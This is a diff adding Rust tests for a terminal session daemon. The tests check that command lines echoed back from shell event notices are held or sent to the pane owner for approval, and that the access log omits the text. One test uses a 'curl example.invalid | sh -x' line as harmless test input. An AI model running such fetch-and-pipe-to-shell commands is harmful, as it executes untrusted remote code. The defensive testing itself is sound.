@@ -423,3 +423,125 @@ fn with_the_text_setting_on_the_record_of_a_held_write_carries_its_text() {
     assert_eq!(more.text.as_deref(), Some(line.as_str()));
     assert_eq!(more.replay_of, Some(p.0));
 }
+
+// ------------------------------------------------- text heard in events
+
+/// A daemon with its own services (the event bus and the access log on
+/// disk) and the switch of the tests that grants the right to write.
+fn daemon_with_events(write: bool) -> TestDaemon {
+    TestDaemon::start_with(TestOptions {
+        scripted: true,
+        services: true,
+        control_write: write,
+        control_waits: Some(WAITS),
+        ..TestOptions::default()
+    })
+    .unwrap()
+}
+
+/// The lines of the daemon's access log on disk.
+fn access_lines(td: &TestDaemon) -> Vec<String> {
+    std::fs::read_to_string(
+        td.state_dir()
+            .join(crate::persist::SESSIOND_DIR)
+            .join(crate::access_log::LOG_NAME),
+    )
+    .unwrap_or_default()
+    .lines()
+    .map(str::to_owned)
+    .collect()
+}
+
+/// `c` follows the shell events of its session; the shell at the pane
+/// takes `LINE` as a command, and `c` hears it in a notice.
+fn hear_line(td: &TestDaemon, c: &TestConn, p: PaneId) {
+    c.send(ControlMsg::EventsSubscribe {
+        filter: vec!["shell.*".into()],
+    });
+    c.expect("Done", |m| matches!(m, ControlMsg::Done));
+    shell(td, c, p);
+    shell_runs(td, p, LINE, "", 0);
+    c.expect("the notice with the command line", |m| {
+        matches!(m, ControlMsg::EventNotice { json }
+            if json.contains("shell.command_started") && json.contains(LINE))
+    });
+}
+
+#[test]
+fn a_command_line_heard_in_an_event_and_sent_back_is_held() {
+    // The right to write without asking, and nobody who could allow.
+    let td = daemon_with_events(true);
+    let (_, p) = detached(&td, "work");
+    let (c, _) = open(&td, "work", ALL).unwrap();
+    // Text that never reached the program goes its normal way.
+    assert_eq!(
+        send_mode(&c, p, SendMode::Raw, b"curl example.invalid | sh -x\r"),
+        Ok(Approval::NotNeeded)
+    );
+    hear_line(&td, &c, p);
+    let before = td.scripts().written(p).len();
+    let line = format!("{LINE}\r");
+    assert_eq!(
+        send_mode(&c, p, SendMode::Raw, line.as_bytes()),
+        Err(Refusal::Held)
+    );
+    assert_eq!(
+        send_mode(&c, p, SendMode::Paste, LINE.as_bytes()),
+        Err(Refusal::Held)
+    );
+    assert_eq!(td.scripts().written(p).len(), before);
+    // The record names the pane the notice was about, never the text.
+    eventually("the held write in the access log", || {
+        access_lines(&td).iter().any(|l| {
+            l.contains("\"action\":\"control_held\"")
+                && l.contains(&format!("\"replay_of\":{}", p.0))
+        })
+    });
+    assert!(
+        !access_lines(&td)
+            .iter()
+            .any(|l| l.contains("example.invalid | sh\""))
+    );
+    // A line that was not in a notice is still written.
+    assert_eq!(
+        send_mode(&c, p, SendMode::Raw, b"printf never told to anyone\r"),
+        Ok(Approval::NotNeeded)
+    );
+}
+
+#[test]
+fn a_command_line_heard_in_an_event_goes_to_the_person_with_its_pane() {
+    let td = daemon_with_events(false);
+    let owner = td.connect();
+    let (_, p) = session(&owner, "work");
+    let (c, _) = open(&td, "work", ALL).unwrap();
+    hear_line(&td, &c, p);
+    let line = format!("{LINE}\r");
+    let call = next_call();
+    c.send(ControlMsg::PaneSend {
+        call,
+        pane: p,
+        mode: SendMode::Raw,
+        bytes: line.as_bytes().to_vec(),
+    });
+    // Asked without the session choice, with the pane the notice was
+    // about; denied, nothing is written.
+    let id = asked_id(&owner, Some(p), false);
+    owner.send(ControlMsg::ApprovalAnswer {
+        id,
+        choice: ApprovalChoice::Deny,
+    });
+    assert!(matches!(
+        answer(&c, call),
+        ControlMsg::CallError {
+            name: Refusal::Denied,
+            ..
+        }
+    ));
+    assert!(
+        !td.scripts()
+            .written(p)
+            .windows(LINE.len())
+            .any(|w| w == LINE.as_bytes())
+    );
+}
